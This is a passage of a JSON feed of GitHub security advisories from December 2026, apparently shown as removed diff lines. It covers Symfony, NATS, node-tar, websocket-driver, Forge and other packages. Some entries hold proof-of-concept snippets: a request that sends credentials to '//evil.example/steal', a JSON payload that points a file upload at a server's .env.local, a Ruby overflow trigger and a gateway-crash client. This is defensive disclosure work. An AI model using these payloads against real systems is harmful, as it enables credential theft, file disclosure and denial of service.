-      "description": "### Description\n\n`X509Authenticator` extracts the user identifier from the Subject DN (Distinguished Name) that the web server passes in `$_SERVER['SSL_CLIENT_S_DN']`. The fix for CVE-2026-45063 anchored that extraction to an RDN (Relative Distinguished Name) boundary:\n\n```php\n'#(?:^|[,/])\\s*(?:emailAddress|1\\.2\\.840\\.113549\\.1\\.9\\.1)=([^,/@]++@[^,/]++)#'\n```\n\n`(?:^|[,/])` is not escape-aware. The expression runs against an already serialized DN, so it cannot tell an RDN separator from a separator character that occurs inside a value. Both serializations a web server can emit are affected, in opposite directions.\n\nUnder RFC 2253, used by Apache and by nginx's `$ssl_client_s_dn`, a comma inside a value is escaped as `\\,`, and the expression reads it as a separator regardless. A certificate whose single `CN` is `jdoe,emailAddress=admin@example.com`, issued to a holder whose genuine address",
-      "severity": "high",
-      "published": "2026-12-01T21:28:47+00:00",
-      "link": "https://github.com/advisories/GHSA-5w3m-mfwg-9f8r"
-    },
-    {
-      "cve": "CVE-2026-123125",
-      "ghsa": "GHSA-4qpf-57w4-m3wc",
-      "title": "Symfony: Ip Constraint public/private Modes Accept IPv4-Mapped and IPv4-Compatible IPv6 Addresses: SSRF Filter Bypass",
-      "description": "### Description\n\n`Symfony\\Component\\Validator\\Constraints\\IpValidator` decides the public, private and reserved classification for the `Ip` constraint's filtered modes solely from PHP's `FILTER_FLAG_NO_PRIV_RANGE` and `FILTER_FLAG_NO_RES_RANGE` flags, with no second check.\n\nThose flags are an incomplete basis for this purpose, in two ways.\n\n**Whole ranges are covered by neither flag.** `100.64.0.0/10` (RFC 6598 shared address space, which is genuinely routed internal space), the TEST-NET ranges `192.0.2.0/24`, `198.51.100.0/24`, `203.0.113.0/24`, and `198.18.0.0/15` (RFC 2544 benchmarking) are accepted by every mode, as is the entire IPv6 special-purpose family: 6to4 (`2002::/16`), Teredo (`2001::/32`), NAT64 (`64:ff9b::/96`, `64:ff9b:1::/48`), documentation (`2001:db8::/32`) and benchmarking (`2001:0002::/48`).\n\n**Classification is also spelling dependent for IPv6.** `::7f00:1` is accep",
-      "severity": "medium",
-      "published": "2026-12-01T21:26:51+00:00",
-      "link": "https://github.com/advisories/GHSA-4qpf-57w4-m3wc"
-    },
-    {
-      "cve": "CVE-2026-121971",
-      "ghsa": "GHSA-gq53-v8w2-gjhj",
-      "title": "Symfony: ScopingHttpClient Sends the Credentials of Its Default Scope to Other Origins Through Network-Path References",
-      "description": "### Description\n\n`ScopingHttpClient` applies the options of a scope, such as `auth_bearer`, `auth_basic`, `headers` or `local_cert`, to the URLs that match that scope only. A relative URL is resolved against the `base_uri` of the default scope, and the options of that scope were merged before the URL was resolved. A network-path reference such as `//evil.example/steal` carries its own host: it resolves to a URL outside of the base URI's origin, which no scope matches, yet it kept the merged options, so the request was sent to that host with the credentials of the default scope. The absolute spelling of the same URL, `https://evil.example/steal`, gets none of them.\n\n```php\n$client = ScopingHttpClient::forBaseUri(HttpClient::create(), 'https://api.example.com/', [\n    'auth_bearer' => 'secret',\n]);\n\n$client->request('GET', '//evil.example/steal'); // sent to evil.example with \"Authorizatio",
-      "severity": "high",
-      "published": "2026-12-01T21:25:28+00:00",
-      "link": "https://github.com/advisories/GHSA-gq53-v8w2-gjhj"
-    },
-    {
-      "cve": "CVE-2026-122053",
-      "ghsa": "GHSA-hqp2-7rr8-hf26",
-      "title": "Symfony: ObjectNormalizer Dotted-Key Property-Path Traversal Bypasses #[Ignore] on Nested Objects",
-      "description": "### Description\n\n`ObjectNormalizer::isAllowedAttribute()` treats any attribute name containing `.` (and, from 6.4, `[`) as writable, and `setAttributeValue()` hands the name straight to `PropertyAccessor::setValue()`, which parses it as a property path and traverses into the nested object.\n\nA payload key such as `customer.admin` therefore writes to `$order->customer->admin`, bypassing the `#[Ignore]` metadata of the nested class. That metadata is only consulted when the nested object is denormalized in its own right, never when it is reached through a path. `#[Groups]` restrictions are not bypassed: the path is only accepted when no groups are passed in the context, and then groups restrict nothing.\n\nNo allowlist stands in the way. When the root class carries no `#[Ignore]` and no `#[Groups]`, `AbstractNormalizer::getAllowedAttributes()` returns `false` and every key in the payload is le",
-      "severity": "medium",
-      "published": "2026-12-01T21:24:11+00:00",
-      "link": "https://github.com/advisories/GHSA-hqp2-7rr8-hf26"
-    },
-    {
-      "cve": "CVE-2026-123339",
-      "ghsa": "GHSA-wg5q-m2ww-f3c9",
-      "title": "Symfony: Inline Fragments Let Untrusted Forwarded Headers Set the Host, Scheme and Port of the URLs Generated for the Main Request",
-      "description": "### Description\n\nWhen a page renders an inline fragment, with `render()` in Twig or with an ESI tag rendered inline because no gateway cache is used, `SubRequestHandler` adds `127.0.0.1` to the trusted proxies while the sub-request runs, with the trusted header set of the application, so that the internal sub-request is trusted. `RouterListener::onKernelFinishRequest()` runs inside that window: when the sub-request finishes, it rebuilds the router's `RequestContext` from the main request with `RequestContext::fromRequest()`. If the main request itself came from `127.0.0.1`, its `X-Forwarded-*` and `Forwarded` headers are then trusted, although the application never declared `127.0.0.1` a trusted proxy.\n\nFrom that point on, every absolute URL the router generates for the rest of the main request takes its host, scheme and port from headers sent by the client: `url()` in Twig, `UrlGenerato",
-      "severity": "low",
-      "published": "2026-12-01T21:22:18+00:00",
-      "link": "https://github.com/advisories/GHSA-wg5q-m2ww-f3c9"
-    },
-    {
-      "cve": "CVE-2026-123119",
-      "ghsa": "GHSA-c7hm-wqwp-f9v8",
-      "title": "Symfony: NoPrivateNetworkHttpClient Does Not Pin the Checked IP of Cached Hosts, Letting DNS Rebinding Enumerate Internal Ports: Incomplete Fix for CVE-2024-50342",
-      "description": "### Description\n\n`NoPrivateNetworkHttpClient` resolves the host of each request and checks the IP before connecting. To make the decorated client connect to that same IP, it passes the IP with the `resolve` option. It also caches the IP of each host. But it passed the IP with `resolve` only when it resolved a host for the first time. On the next requests to the same host, the decorated client resolved the host again by itself.\n\nAn attacker who controls the DNS of a host can use DNS rebinding. The first lookup then returns a public IP and the next ones a private IP. When an application sends several requests to that host through the same client, the later requests connect to the private IP. This happens for example when an application fetches several URLs of a repository provided by a user. The check of the `primary_ip` in the `on_progress` callback still aborts the request before anythin",
-      "severity": "low",
-      "published": "2026-12-01T21:21:00+00:00",
-      "link": "https://github.com/advisories/GHSA-c7hm-wqwp-f9v8"
-    },
-    {
-      "cve": "CVE-2026-58250",
-      "ghsa": "GHSA-3g5q-cfh2-cq67",
-      "title": "NATS Server: Denial of service via repeated pre-authentication leafnode INFO messages",
-      "description": "### Background\n\nNATS.io is a high performance open source pub-sub distributed communication technology, built for the cloud, on-premise, IoT and edge computing.\n\nThe NATS Server supports leafnode connections between servers.\n\n### Problem Description\n\nAn unauthenticated peer with network access to a leafnode listener with compression enabled could crash the server during the pre-authentication leafnode handshake.\n\nThe issue occurs after repeated leafnode `INFO` protocol messages before a leafnode connection had completed authentication and account setup. Certain state expected later in the handshake could be nil and then later dereferenced, causing a process panic.\n\n### Affected Versions\n\nVersions v2.12.7, v2.11.16 and below are vulnerable. The issue is fixed in v2.12.8 and v2.11.17.\n\n### Workarounds\n\nDisabling leafnode compression can mitigate the issue until fixed versions are deployed.",
-      "severity": "high",
-      "published": "2026-12-01T21:20:07+00:00",
-      "link": "https://github.com/advisories/GHSA-3g5q-cfh2-cq67"
-    },
-    {
-      "cve": "CVE-2026-118515",
-      "ghsa": "GHSA-h38r-xrmh-cwhr",
-      "title": "Symfony: The Serializer Builds UploadedFile Objects From Request Data, Letting a Client Point an Upload at Any Server File",
-      "description": "### Description\n\n`DataUriNormalizer` builds `\\SplFileInfo`, `\\SplFileObject` and `Symfony\\Component\\HttpFoundation\\File\\File` objects from data URIs, for those exact types only. A property typed with a subclass of them, like `UploadedFile`, was left to `ObjectNormalizer`, which instantiated it through its constructor from the denormalized data, path, original name and `test` flag included. With `#[MapRequestPayload]` and a DTO holding an `UploadedFile` property, which is how uploads are mapped in Symfony 8.1, a request needs no upload at all to make the application handle any file of the server as one:\n\n```json\n{\"name\": \"x\", \"image\": {\"path\": \"/path/to/project/.env.local\", \"originalName\": \"a.png\", \"test\": true}}\n```\n\nThe same works with a form body, and with any code that deserializes untrusted data into a type holding such a property, on every maintained branch. `test: true` makes `Uplo",
-      "severity": "high",
-      "published": "2026-12-01T21:17:23+00:00",
-      "link": "https://github.com/advisories/GHSA-h38r-xrmh-cwhr"
-    },
-    {
-      "cve": "CVE-2026-141523",
-      "ghsa": "GHSA-cjpr-jw2g-fw99",
-      "title": "Ruby JSON: Out of Bound Write in parser when `allow_control_characters: true` is enabled",
-      "description": "### Summary\n\nParsing invalid JSON with the `allow_control_characters: true` option enabled can result in an out of bound write, potentially corrupting the heap, but more likely a VM crash.\n\n### Details\n\nIf an ASCI control character is preceded by a backslash, the bound checks can be defeated.\n\nOriginally fixed as a regular bug in `json` `1.9.3`.\n\n### Proof of concept\n\nThe issue can easily be reproduced with a backslash followed by a control character. Some padding is required.\n\n```ruby\nrequire \"json\"\ndoc = '\"' + (\"A\" * 4096) + \"\\\\\\x01\" + '\"'\nJSON.parse(doc, allow_control_characters: true)\n```\n\n### Impact\n\nIf the `allow_control_characters: true` option is used to parse untrusted input, it could be used as a DOS vector.",
-      "severity": "medium",
-      "published": "2026-12-01T21:15:43+00:00",
-      "link": "https://github.com/advisories/GHSA-cjpr-jw2g-fw99"
-    },
-    {
-      "cve": "CVE-2026-118516",
-      "ghsa": "GHSA-xqw3-x93m-887x",
-      "title": "Symfony: Host Placeholders Can Match the Start of the Path in Compiled URL Matchers, Bypassing Path-Based Access Control",
-      "description": "### Description\n\nFor routes that have a host, `CompiledUrlMatcher` matches the string `$host.'.'.$pathinfo` against the host regexp followed by the path regexp. A host placeholder could match `/`, so it could eat the start of the path, while `UrlMatcher` matches the host and the path separately and finds no route. Rules that look at the path, such as `access_control` entries and the `pattern` of firewalls, judge the real path, so they do not apply, while the controller of the route runs.\n\nWith the route `/admin/report/{id}`, the host `app.{domain}` and `access_control: [{ path: ^/admin, roles: ROLE_ADMIN }]`, an anonymous request for `/admin/report/1` is sent to the login page, while one with the host `app` and the path `/x./admin/report/1` reaches the controller, with `domain=\"/x\"`. With the requirement `domain: .+`, the real host name works: `app.example.com` and `/x./admin/report/1` m",
-      "severity": "medium",
-      "published": "2026-12-01T21:13:26+00:00",
-      "link": "https://github.com/advisories/GHSA-xqw3-x93m-887x"
-    },
-    {
-      "cve": "CVE-2026-140252",
-      "ghsa": "GHSA-25mm-r35j-6hgm",
-      "title": "node-tar UnpackSync never completes sync-stream extraction after any failing entry (PEND/UNPEND imbalance)",
-      "description": "### Summary\nWhen node-tar's synchronous stream extraction (`tar.x({ sync: true })` without the `file` option, or a directly-constructed `UnpackSync` stream) processes any archive entry that fails, the stream never emits `end`, `finish`, or `close`. A single failing entry, for example a hardlink whose target does not exist (one 512-byte entry), emits a `TAR_ENTRY_ERROR` warning and then hangs the stream. Consumers that await stream completion hang indefinitely on hostile or merely damaged input, with no error to catch because the warning is non-fatal by design.\n\n### Details\n`Unpack` (async) brackets each entry's filesystem work with `[PEND]()` / `[UNPEND]()` to hold the stream open until every entry settles; `[MAYBECLOSE]` emits completion only when `PENDING === 0`:\n\n```ts\n// src/unpack.ts:244-246\n[MAYBECLOSE]() { if (this[ENDED] && this[PENDING] === 0) { /* emit prefinish/finish/end */ }",
-      "severity": "high",
-      "published": "2026-12-01T19:27:34+00:00",
-      "link": "https://github.com/advisories/GHSA-25mm-r35j-6hgm"
-    },
-    {
-      "cve": "CVE-2026-140015",
-      "ghsa": "GHSA-7c6x-34q5-4g2j",
-      "title": "websocket-driver: Memory exhaustion triggered by buffering of data received after socket is closed",
-      "description": "### Summary\n\nA WebSocket server implemented using `websocket-driver` can be made to buffer data in memory indefinitely by a client that connects, sends a single close frame, and then leaves its side of the connection open while it continues to send more data over the connection.\n\n### Details\n\nWhen used as documented, a server handles WebSocket connections by piping all bytes received over a TCP socket into the `driver` object provided by this library. On receipt of a WebSocket close frame, the driver emits a `close` event, which the caller should handle by closing the TCP socket. However, since TCP allows sockets to remain half-open, the client can keep its side of the socket open and keep sending data. Due to the state the driver enters after the `close` event, this data will be buffered in memory but never consumed by the parser. An attacker can exploit this by sending an indefinite st",
-      "severity": "high",
-      "published": "2026-12-01T19:12:57+00:00",
-      "link": "https://github.com/advisories/GHSA-7c6x-34q5-4g2j"
-    },
-    {
-      "cve": "CVE-2026-140001",
-      "ghsa": "GHSA-7487-9gcw-9w8w",
-      "title": "websocket-driver: Memory exhaustion triggered by buffering of zero-length fragmented frames",
-      "description": "### Summary\n\nA server accepting WebSocket connections using `websocket-driver` can be made to run out of memory by a client sending an indefinite stream of zero-length fragmented message frames.\n\n### Details\n\nThe WebSocket protocol allows messages to be delivered as a series of \"fragment\" frames. `websocket-driver` buffers all the individual fragments it receives and then concatenates them all when the final fragment is received. By sending a stream of zero-length fragment frames, a client can make the driver store a growing array of zero-length `Buffer` objects in memory, eventually causing it to run out of heap space.\n\nThis has been mitigated by discarding zero-length fragments when buffering, and by concatenating all received buffers when the number received reaches a certain amount, specifically 1,000,000. websocket-driver does not concatenate buffers on every received frame as this ",
-      "severity": "high",
-      "published": "2026-12-01T19:12:33+00:00",
-      "link": "https://github.com/advisories/GHSA-7487-9gcw-9w8w"
-    },
-    {
-      "cve": "CVE-2026-140002",
-      "ghsa": "GHSA-v674-7268-hvqh",
-      "title": "websocket-driver: Memory exhaustion triggered by buffering of data received after socket is closed",
-      "description": "### Summary\n\nA WebSocket server implemented using `websocket-driver` can be made to buffer data in memory indefinitely by a client that connects, sends a single close frame, and then leaves its side of the connection open while it continues to send more data over the connection.\n\n### Details\n\nWhen used as documented, a server handles WebSocket connections by piping all bytes received over a TCP socket into the `driver` object provided by this library. On receipt of a WebSocket close frame, the driver emits a `close` event, which the caller should handle by closing the TCP socket. However, since TCP allows sockets to remain half-open, the client can keep its side of the socket open and keep sending data. Due to the state the driver enters after the `close` event, this data will be buffered in memory but never consumed by the parser. An attacker can exploit this by sending an indefinite st",
-      "severity": "high",
-      "published": "2026-12-01T19:10:56+00:00",
-      "link": "https://github.com/advisories/GHSA-v674-7268-hvqh"
-    },
-    {
-      "cve": "CVE-2026-140095",
-      "ghsa": "GHSA-3qgw-g8j9-rcg4",
-      "title": "python-semver: Super-quadratic ReDoS in _LAST_NUMBER via attacker-controlled version strings",
-      "description": "## Summary\n`python-semver/python-semver` is the Python Semantic Versioning library published on PyPI as `semver`. At `src/semver/version.py:95` it defines:\n\n```python\n_LAST_NUMBER = re.compile(r\"(?:[^\\d]*(\\d+)[^\\d]*)+\")\n```\n\nThe pattern is used by `bump_build()` to find and increment the last numeric component of a version string's build metadata. Its outer repeated group `(?:[^\\d]*(\\d+)[^\\d]*)+` contains two unbounded `[^\\d]*` quantifiers plus `\\d+`, and adjacent repetitions can consume the same run of non-digit characters. When the build metadata is a long alphabetic string with no digits, the engine must try an enormous number of ways to divide that run among the quantifiers before the overall match fails, producing super-quadratic catastrophic backtracking, a CWE-1333 (Inefficient Regular Expression Complexity / ReDoS) condition.\n\nThe vulnerability is reachable end to end through the",
-      "severity": "high",
-      "published": "2026-12-01T19:08:01+00:00",
-      "link": "https://github.com/advisories/GHSA-3qgw-g8j9-rcg4"
-    },
-    {
-      "cve": "CVE-2026-140098",
-      "ghsa": "GHSA-qppr-rxr4-jjq2",
-      "title": "Vite [beta only]: files otuside `server.fs.allow` and not included in `server.fs.deny` can be served by two requests using `?worker`",
-      "description": "> [!IMPORTANT]\n> **This advisory only affects beta versions.**\n\n### Summary\n\nWith 8.4.0-beta.1, the contents of files that are outside [`server.fs.allow`](https://vite.dev/config/server-options#server-fs-allow) and not included in [`server.fs.deny`](https://vite.dev/config/server-options#server-fs-deny) can be returned to the browser.\n\n### Impact\n\nOnly apps that match the following conditions are affected:\n\n- explicitly exposes the Vite dev server to the network (using `--host` or [`server.host` config option](https://vitejs.dev/config/server-options.html#server-host))\n- the sensitive file exists is not specified by [server.fs.deny](https://vite.dev/config/server-options#server-fs-deny)\n- Uses v8.4.0-beta.1\n\n### Details\n\nIn 8.4.0-beta.1, a dev server can be made to serve any file outside `server.fs.allow` that is not matched by `server.fs.deny`, with two unauthenticated GET requests and ",
-      "severity": "medium",
-      "published": "2026-12-01T19:02:48+00:00",
-      "link": "https://github.com/advisories/GHSA-qppr-rxr4-jjq2"
-    },
-    {
-      "cve": "CVE-2026-140014",
-      "ghsa": "GHSA-8wcq-xq25-7fhm",
-      "title": "cookie: Private cookie nonces can repeat in processes that fork",
-      "description": "## Who is affected\n\nOnly applications that call `fork()` and then add private (encrypted) cookies on the thread that forked, in more than one of the resulting processes. This is an uncommon way to deploy a Rust web application. In particular:\n\n * **Rocket is not affected.**\n * **axum is not affected as normally run.** It is affected only when an application forks worker processes itself and runs each on a current-thread runtime. See \"Rocket and axum\" below.\n * Applications that never fork are not affected. This includes all applications on Windows.\n * Signed cookies (`SignedJar`) are not affected.\n\nThe exact conditions are listed under \"Conditions\" below.\n\n## Description\n\nPrivate cookies are sealed with AES-256-GCM using a random 96-bit nonce. Affected versions drew the nonce from `rand`'s thread-local generator, `rand::thread_rng()`. That generator hands out bytes from an internal buffe",
-      "severity": "medium",
-      "published": "2026-12-01T19:00:12+00:00",
-      "link": "https://github.com/advisories/GHSA-8wcq-xq25-7fhm"
-    },
-    {
-      "cve": "CVE-2026-140099",
-      "ghsa": "GHSA-w73w-hhm4-q25p",
-      "title": "Forge: RSA multi-prime private keys are read as two-prime keys, and signatures leak a factor of the modulus",
-      "description": "### Summary\n\n`pki.privateKeyFromPem()` and `pki.privateKeyFromAsn1()` ignore the RSAPrivateKey version and the otherPrimeInfos field, so a multi-prime RSA key is read with only its first two primes. Signatures made with such a key are invalid, and each one reveals a factor of the modulus to anyone who sees it. Fixed in node-forge 1.4.4.\n\n### Details\n\nRFC 8017 (A.1.2) allows RSA private keys with more than two primes: version 1, with the extra primes in `otherPrimeInfos`. node-forge only supports two-prime keys, but `pki.privateKeyFromAsn1()` in `lib/rsa.js` (used by `pki.privateKeyFromPem()`, PKCS#8 and PKCS#12 key parsing) never checked the version, and ASN.1 validation ignores the extra field. A multi-prime key is therefore read as if it were a two-prime key with modulus n, primes p and q, and the CRT values for p and q.\n\nforge's private-key operation uses the CRT with p and q, so its ",
-      "severity": "low",
-      "published": "2026-12-01T18:42:05+00:00",
-      "link": "https://github.com/advisories/GHSA-w73w-hhm4-q25p"
-    },
-    {
-      "cve": "CVE-2026-140102",
-      "ghsa": "GHSA-hvp5-3mrg-q5hg",
-      "title": "http-proxy-middleware: Unauthenticated remote gateway crash via an `Upgrade` request to a path outside `pathFilter` followed by a TCP RST (ws: true)",
-      "description": "### Proof of concept\n\n1. run `gateway.js`\n```js\nimport http from \"http\";\nimport { createProxyMiddleware } from \"http-proxy-middleware\";\n\nconst neverTrigger = () => console.log(\"neverTrigger\");\n\nconst proxy = createProxyMiddleware({\n  target: \"http://example.com\",\n  pathFilter: \"/ws\",\n  ws: true,\n  on: { error: neverTrigger }\n});\nconst server = http.createServer((req, res) => proxy(\n  req,\n  res,\n  () => res.writeHead(404).end()\n));\nserver.on(\"upgrade\", proxy.upgrade);\nserver.on(\"error\", neverTrigger);\nserver.on(\"clientError\", neverTrigger);\nserver.listen(5056, \"127.0.0.1\");\n```\n2. run `client.js`\n```js\nimport net from \"net\";\n\nconst socket = net.connect(5056, \"127.0.0.1\", () => {\n  socket.write(\"GET / HTTP/1.1\\r\\nHost: 127.0.0.1\\r\\nConnection: Upgrade\\r\\nUpgrade: websocket\\r\\n\\r\\n\");\n  setTimeout(() => socket.resetAndDestroy(), 100);\n});\n```\n3. gateway process crash\n```\nnode:events:505\n  ",
-      "severity": "high",
-      "published": "2026-12-01T18:41:09+00:00",
-      "link": "https://github.com/advisories/GHSA-hvp5-3mrg-q5hg"
-    },
-    {
-      "cve": null,
-      "ghsa": "GHSA-955h-xwp6-26x3",
-      "title": "SiYuan Publish service exposes block memos to Readers",
-      "description": "### Impact\n\nThe SiYuan Publish service could include editor-authored block memos in rendered block responses sent to Readers. Visitors could also receive those memos when Publish authentication was disabled. This exposed private memo text associated with blocks the visitor could already read.\n\n### Affected versions and fix\n\nStable releases through 3.8.11 are affected. The 3.8.12 previews through alpha.3 and builds from the v3.9.0-alpha.1 source tag also predate the fix.\n\nThe fix targets SiYuan 3.8.12. Publish rendering omits block memos and inline memo text from Reader responses while preserving the visible document content. Administrator editing continues to show the original memos.\n\n[Security fix commit](https://github.com/siyuan-note/siyuan/commit/b54e69e74e6395e5382e65ff6545beec091fe541)",
-      "severity": "medium",
-      "published": "2026-12-01T18:39:28+00:00",
-      "link": "https://github.com/advisories/GHSA-955h-xwp6-26x3"
-    },
-    {
-      "cve": "CVE-2026-140012",
-      "ghsa": "GHSA-6jpm-p5cq-9q44",
-      "title": "Terser: Input sourcemap sourcesContent leaks, revealing input source code",
-      "description": "### Impact\n\nLeakage of user source code, which may include comments, constants with secret tokens, etc.\n\nWhen using Terser with an input sourcemap (sourceMap.content), and this input sourcemap has original source information (`sourcesContent`), Terser leaks this `sourcesContent` into the output, even when the user specified `includeSources: false` to opt-out.\n\n### Details\n\nTo help developers debug their JS applications, Terser's minify function reads and produces [source maps](https://developer.mozilla.org/en-US/docs/Glossary/Source_map).\n\nTo minify a JS file that has a corresponding source map, and generate a source map in turn, we call Terser's minify function like so:\n\n```js\nconst out = await minify(INPUTFILE, {\n    sourceMap: {\n        content: INPUTMAP,\n    },\n});\nout.map // output source map\n```\n\nSource maps may contain the content of files, in their `sourcesContent` property. File",
-      "severity": "medium",
-      "published": "2026-12-01T18:35:11+00:00",
-      "link": "https://github.com/advisories/GHSA-6jpm-p5cq-9q44"
     }
   ]
 }
